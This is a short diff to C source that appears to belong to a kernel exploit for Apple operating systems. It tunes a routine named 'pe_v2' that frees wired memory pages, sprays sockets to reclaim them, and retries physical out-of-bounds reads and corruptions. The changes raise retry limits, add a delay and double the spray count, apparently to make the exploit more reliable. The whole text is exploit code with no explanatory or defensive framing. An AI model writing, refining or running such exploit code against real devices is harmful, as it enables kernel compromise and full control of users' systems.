@@ -72,11 +72,11 @@ kern_return_t mach_vm_deallocate(vm_map_t target, mach_vm_address_t address,
 #define WIRED_DEALLOC_PACE_EVERY       2048
 #define WIRED_DEALLOC_PACE_US          1000
 #define PE_V2_MIN_NEW_SOCKETS_PER_PAGE 128
-#define PE_V2_MAX_FREED_WIRED_PER_MAPPING 32
+#define PE_V2_MAX_FREED_WIRED_PER_MAPPING 64
 #define PE_V2_MAX_MAPPING_RECYCLES     4
 #define PE_V2_RECYCLE_WAIT_SECONDS     3
-#define PHYSICAL_OOB_READ_RETRY_LIMIT  3
-#define PHYSICAL_OOB_CORRUPT_RETRY_LIMIT 3
+#define PHYSICAL_OOB_READ_RETRY_LIMIT  5
+#define PHYSICAL_OOB_CORRUPT_RETRY_LIMIT 5
 #define MAX_MLOCK                      4096
 
 #define PE_V2_MAX_RETRIES              15
@@ -1303,9 +1303,11 @@ static bool pe_v2(void) {
                 wiredAddrs[trackedIdx] = wiredAddrs[--wiredEntriesCount];
                 freedWiredPagesThisMapping++;
 
+                usleep(200);
+
                 uint64_t socketsBeforePage = fastSocketPortsCount;
                 for (uint64_t sc = 0;
-                     sc < maxSocketsCount / splitCount &&
+                     sc < (maxSocketsCount / splitCount) * 2 &&
                      fastSocketPortsCount < maxSocketsCount;
                      sc++) {
                     mach_port_t port = spray_socket_fast();
